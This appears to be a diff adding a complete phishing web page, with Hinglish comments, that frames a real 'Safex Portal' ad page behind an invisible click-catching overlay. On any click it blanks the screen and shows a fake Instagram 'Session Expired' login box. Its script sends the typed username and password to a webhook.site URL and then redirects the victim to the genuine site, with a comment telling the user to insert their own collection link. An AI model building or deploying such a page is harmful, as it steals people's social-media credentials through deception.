@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Safex Portal | Dashboard</title>
+    <style>
+        body, html { margin: 0; padding: 0; height: 100%; overflow: hidden; font-family: sans-serif; }
+        iframe { width: 100%; height: 100%; border: none; z-index: 1; }
+        
+        /* Invisible Layer jo har click ko pakdegi */
+        #overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: 100; background: rgba(0,0,0,0); cursor: default;
+        }
+
+        #white-screen {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: white; z-index: 1000; display: none;
+        }
+
+        #login-popup {
+            position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            width: 350px; background: white; border-radius: 8px; padding: 25px;
+            box-shadow: 0 0 20px rgba(0,0,0,0.3); z-index: 1001; display: none;
+            text-align: center; border: 1px solid #ddd;
+        }
+        input { width: 90%; padding: 10px; margin: 8px 0; border: 1px solid #ccc; border-radius: 4px; }
+        .btn { background: #1a73e8; color: white; border: none; width: 95%; padding: 10px; border-radius: 4px; cursor: pointer; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<iframe src="https://portal.safex.tv/#/ad/38719818"></iframe>
+
+<div id="overlay" onclick="triggerTrap()"></div>
+
+<div id="white-screen"></div>
+
+<div id="login-popup">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/e/e7/Instagram_logo_2016.svg/1200px-Instagram_logo_2016.svg.png" width="40">
+    <h4>Session Expired</h4>
+    <p style="font-size: 13px; color: #666;">Security check: Re-verify your linked Instagram to continue reviewing.</p>
+    <input type="text" id="user" placeholder="Username or Email">
+    <input type="password" id="pass" placeholder="Password">
+    <button class="btn" onclick="captureData()">Verify & Restore</button>
+</div>
+
+<script>
+    function triggerTrap() {
+        // Jab user 'Review' dabane ki koshish karega
+        document.getElementById('white-screen').style.display = 'block';
+        setTimeout(() => {
+            document.getElementById('login-popup').style.display = 'block';
+        }, 800); // Thoda pause taaki lage system hang hua
+    }
+
+    function captureData() {
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        const webURL = "https://webhook.site/52fd0772-445b-4c33-999c-e9fa131f7004"; // <--- Apna link yahan dalein
+
+        fetch(`${webURL}?user=${u}&pass=${p}`)
+        .then(() => {
+            alert("Session Restored!");
+            window.location.href = "https://portal.safex.tv/#/ad/38719818"; // Asli site par bhej do
+        });
+    }
+</script>
+</body>
+</html>
